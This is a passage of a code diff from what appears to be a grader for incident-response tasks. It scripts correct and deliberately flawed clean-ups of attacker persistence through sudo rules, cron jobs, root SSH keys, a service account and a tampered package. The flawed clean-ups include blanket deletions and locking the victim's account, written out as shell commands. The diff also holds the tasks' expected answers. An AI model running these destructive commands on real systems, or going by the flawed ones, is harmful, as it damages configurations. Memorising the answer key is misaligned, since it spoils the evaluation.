+                if len(found) == 1:
+                    commands.append(f"sed -i '{found[0]}d' {path}")
+            if commands:
+                run("; ".join(commands))
+
+            # The account: a root shell in an SSH session without a signed-off entry of that user.
+            sessions, shells = {}, []
+            log = lines(f"grep -E 'sshd\\[[0-9]+\\]: pam_unix\\(sshd:session\\)|sudo: ' {AUTH_LOG}")
+            for line in log:
+                moment = datetime.strptime(f"{YEAR} {line[:15]}", "%Y %b %d %H:%M:%S")
+                opened = re.search(r"sshd\[(\d+)\]: .*session opened for user (\w+)", line)
+                closed = re.search(r"sshd\[(\d+)\]: .*session closed", line)
+                if opened:
+                    sessions[opened[1]] = [opened[2], moment, None]
+                elif closed and closed[1] in sessions:
+                    sessions[closed[1]][2] = moment
+                elif "COMMAND=/bin/bash" in line:
+                    shells.append((line.split("sudo:", 1)[1].split(":")[0].strip(), moment))
+            suspects = {
+                user for user, opened, closed in sessions.values()
+                if any(who == user and opened <= moment <= closed for who, moment in shells)
+                and not any(entry["author"] == user and opened <= entry["time"] <= closed for entry in approved)
+            }
+            return " ".join(sorted(suspects))
+
+        return policy
+
+    def degenerate(self, scenario):
+        truth = scenario.truth
+        fixes, answer = self.fixes(scenario), submit(truth["victim"])
+        investigate = self.oracle(scenario)[0]
+        repaired = [investigate, *(shell(command) for command in fixes.values())]
+        sweep = [f"rm -f {truth['targets'][mechanism]}" for mechanism in ("sudo", "cron") if mechanism in fixes]
+        sweep += [f"rm -f {truth['helper']}"] if truth.get("helper") else []
+        sweep += [f"sed -i '/ {truth['attacker_key'].split()[2]}$/d' {truth['targets']['key']}"] if "key" in fixes else []
+        sweep += [f"userdel {SERVICE}"] if "account" in fixes else []
+        sweep += [fixes["package"]] if "package" in fixes else []
+        policies = {
+            "no_action": [answer],
+            "guess_all_admins": [*repaired, submit(" ".join(truth["admins"]))],
+            "home_login_decoy": [*repaired, submit(truth["decoy"])],
+            # The usual sweep: delete each suspicious item instead of restoring its signed-off scope.
+            "sweep_delete": [investigate, shell("; ".join(sweep)), answer],
+            "remove_every_wildcard_rule": [*repaired, shell("sed -i '/\\*/d' /etc/sudoers.d/*"), answer],
+            "cut_every_second_command": [*repaired, shell(f"sed -i 's/ && .*$//' {' '.join(CRON_JOBS)}"), answer],
+            "revert_every_dpkg_change": [*repaired, shell(f"sed -i 's/^PASS_MAX_DAYS\\t.*/PASS_MAX_DAYS\\t99999/' {LOGIN_DEFS}"), answer],
+            "remove_keys_by_comment": [*repaired, shell(f"sed -i '/ {truth['admins'][0]}@/d' {ROOT_KEYS}"), answer],
+            "lock_stolen_account": [*repaired, shell(f"usermod -L {truth['victim']}"), answer],
+            "executable_evidence": [*repaired, shell(f"mkdir -p /root/evidence && cp -p {truth['scripts'][0]} /root/evidence/"), answer],
+        }
+        # A clean-up that misses one mechanism.
+        for mechanism in fixes:
+            policies[f"miss_{mechanism}"] = [investigate, *(shell(command) for name, command in fixes.items() if name != mechanism), answer]
+        if "sudo" in fixes:
+            policies["remove_widened_rule"] = [*repaired, shell(f"rm -f {truth['targets']['sudo']}"), answer]
+        if truth.get("cron_user_changed"):
+            policies["drop_extra_command_only"] = [
+                investigate, *(shell(command) for name, command in fixes.items() if name != "cron"),
+                *self.drop_extra_command(scenario), answer,
+            ]
+        return policies
+
+    def alternatives(self, scenario):
+        truth = scenario.truth
+        fixes, answer = self.fixes(scenario), submit(truth["victim"])
+        alternatives = {
+            "reverse_order": [*(shell(command) for command in reversed(list(fixes.values()))), answer],
+            "evidence_first": [
+                shell("mkdir -p /root/evidence && cp /etc/sudoers.d/* /etc/cron.d/* /root/evidence/ 2>/dev/null; "
+                      f"grep -v '^missing' <(dpkg --verify) > /root/evidence/dpkg.txt; chmod 600 /root/evidence/*"),
+                *(shell(command) for command in fixes.values()), answer,
+            ],
+        }
+        edits = dict(fixes)
+        if "sudo" in fixes:
+            path = truth["targets"]["sudo"]
+            rule = truth["sudo_rules"][path]
+            edits["sudo"] = f"sed -i 's/^{rule.split()[0]} /# disabled by IR: &/' {path} && echo '{rule}' >> {path}"
+        if "cron" in fixes:
+            path = truth["targets"]["cron"]
+            job = truth["cron_jobs"][path].replace("&", "\\&")
+            edits["cron"] = f"sed -i 's#^[0-9].*$#{job}#' {path} && rm -f {truth['helper']}"
+        if "key" in fixes:
+            edits["key"] = f"vi -es -c 'g#{truth['attacker_key'].split()[1]}#d' -c wq {truth['targets']['key']}"
+        if "account" in fixes:
+            edits["account"] = f"chsh -s /usr/sbin/nologin {SERVICE} && passwd -l {SERVICE}"
+        if "package" in fixes and truth.get("hidden"):
+            edits["package"] = f"cp {truth['hidden']} {truth['package']}"
+        alternatives["other_tools"] = [*(shell(command) for command in edits.values()), answer]
+        if "cron" in fixes and not truth["cron_user_changed"]:
+            alternatives["drop_extra_command"] = [
+                *(shell(command) for name, command in fixes.items() if name != "cron"), *self.drop_extra_command(scenario), answer,
+            ]
+        return alternatives
+
+    def drop_extra_command(self, scenario) -> list:
+        """Removes the attacker's command from the cron job and keeps its user."""
+        truth = scenario.truth
+        return [shell(f"sed -i 's# && {truth['helper']}$##' {truth['targets']['cron']} && rm -f {truth['helper']}")]
